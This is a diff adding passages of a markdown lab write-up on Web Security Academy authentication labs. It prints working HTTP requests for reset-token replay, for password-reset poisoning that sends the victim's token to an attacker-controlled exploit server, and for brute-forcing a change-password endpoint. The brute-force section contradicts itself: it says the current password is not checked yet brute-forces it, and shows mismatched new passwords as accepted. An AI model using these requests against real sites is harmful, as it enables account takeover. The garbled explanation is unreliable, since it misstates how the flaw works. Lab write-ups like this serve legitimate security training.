+Connection: keep-alive
+
+temp-forgot-password-token=hvqq66axqlws4ergx2qv5jxskapn96bx&username=carlos&new-password-1=peter1&new-password-2=peter1
+```
+
+The server responds `HTTP/2 302 Found` with `Location: /` confirming the password was changed for `carlos`.
+
+
+
+Root cause: Password reset token not validated to belong to the username supplied in the request body; the same token can be replayed for a different user.
+</details>
+
+---
+
+<details>
+<summary>11. Password reset poisoning via middleware</summary>
+
+**Screenshots:**
+
+![Forgot password page](images/11-password-reset-poisoning-via-middleware/01-forgot-user.png)
+![Burp request showing forgot-password POST](images/11-password-reset-poisoning-via-middleware/02-burp-request.png)
+![Reset confirmation page](images/11-password-reset-poisoning-via-middleware/03-reset-confirm.png)
+![Burp token showing reset link](images/11-password-reset-poisoning-via-middleware/04-burp-token.png)
+![Burp history showing username=wiener](images/11-password-reset-poisoning-via-middleware/05-burp-history.png)
+![Burp forwarded request with X-Forwarded-Host](images/11-password-reset-poisoning-via-middleware/06-burp-forwarded.png)
+
+The password reset email contains a reset link generated by the application. The application trusts the `Host` header (or `X-Forwarded-Host` when behind a proxy/middleware) to construct the absolute URL of the reset link. By supplying a malicious `X-Forwarded-Host` header pointing to an exploit server, the reset link in the victim's email points to the attacker's server instead of the legitimate application. When the victim clicks the link, the reset token is sent to the attacker's server, allowing the attacker to reset the victim's password.
+
+Burp request with poisoned Host header:
+
+```
+POST /forgot-password HTTP/2
+Host: 0ac00035044c196881a608f200370076.web-security-academy.net
+X-Forwarded-Host: exploit-0ab400820441196e81b6075c015700a5.exploit-server.net/exploit
+Cookie: session=ZORBKKLZt7tvrIHBhQEqbT VwOweVy 4hw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+Origin: https://0ac00035044c196881a608f200370076.web-security-academy.net
+Referer: https://0ac00035044c196881a608f200370076.web-security-academy.net/forgot-password
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+
+username=carlos
+```
+
+The exploit server's access log captures the GET request containing the reset token:
+
+```
+GET /forgot-password?temp-forgot-password-token=<token> HTTP/1.1
+```
+
+The attacker then uses the captured token to reset carlos's password directly.
+
+
+
+Root cause: Application trusts the Host/X-Forwarded-Host header to construct the reset link URL; attacker can poison the link to capture reset tokens.
+</details>
+
+---
+
+<details>
+<summary>12. Password brute-force via password change</summary>
+
+**Screenshots:**
+
+![Login page as wiener](images/12-password-brute-force-via-password-change/01-login-wiener.png)
+![My account change password form](images/12-password-brute-force-via-password-change/02-my-account.png)
+![Burp proxy showing change-password request](images/12-password-brute-force-via-password-change/03-burp-proxy.png)
+![Burp repeater request](images/12-password-brute-force-via-password-change/04-burp-repeater.png)
+![Burp repeater second request](images/12-password-brute-force-via-password-change/05-burp-repeater-2.png)
+![Burp repeater third request](images/12-password-brute-force-via-password-change/06-burp-repeater-3.png)
+![Password wordlist](images/12-password-brute-force-via-password-change/07-wordlist.png)
+![Burp intruder positions](images/12-password-brute-force-via-password-change/08-intruder.png)
+![Burp intruder results](images/12-password-brute-force-via-password-change/09-intruder-results.png)
+![Burp intruder results second](images/12-password-brute-force-via-password-change/10-intruder-results-2.png)
+![Login page as carlos](images/12-password-brute-force-via-password-change/11-login-carlos.png)
+![Completed lab page](images/12-password-brute-force-via-password-change/12-completed.png)
+
+The change-password endpoint does not verify that the current password is correct before accepting a new one. The request body contains `username`, `current-password`, `new-password-1`, and `new-password-2`, but the server only checks that the two new passwords match each other-not that `current-password` matches the account's actual password.
+
+By brute-forcing the `current-password` field against `wiener`, the server responds differently when the guess is correct: instead of "Current password is incorrect" or "New passwords do not match", it accepts the change and redirects. The correct current password `1234` allows setting a new password for `wiener`, after which `carlos`'s account can be accessed.
+
+Burp Intruder request:
+
+```
+POST /my-account/change-password HTTP/2
+Host: 0a2b00fa04e3b1ee8048ad5d0024003d.web-security-academy.net
+Cookie: session=37C3ttekLLNuW20pS3MaJSSaVUzByWZu; session=CTrExR7xZ6AwZTL22VsxhHQF2GQ7JdbM
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 78
+Origin: https://0a2b00fa04e3b1ee8048ad5d0024003d.web-security-academy.net
+Referer: https://0a2b00fa04e3b1ee8048ad5d0024003d.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+
+username=wiener&current-password=1234&new-password-1=1236&new-password-2=1234
+```
+
+Intruder results show `current-password=1234` returns `status=200` with `len=199` (different from error responses), indicating the password was accepted.
+
+
+
+Root cause: Change-password endpoint does not verify that the current password is correct before accepting a new one.
+</details>
+
+---
+
+<details>
+<summary>13. Broken brute-force protection, multiple credentials per request</summary>
+**Screenshots:
+
+*No screenshots available yet for this section, maybe next time*
+
+</details>
+
+---
+
+<details>
+<summary>14. 2FA bypass using a brute-force attack</summary>
+**Screenshots:
+
+*No screenshots available yet for this section, maybe next time*
 
 </details>
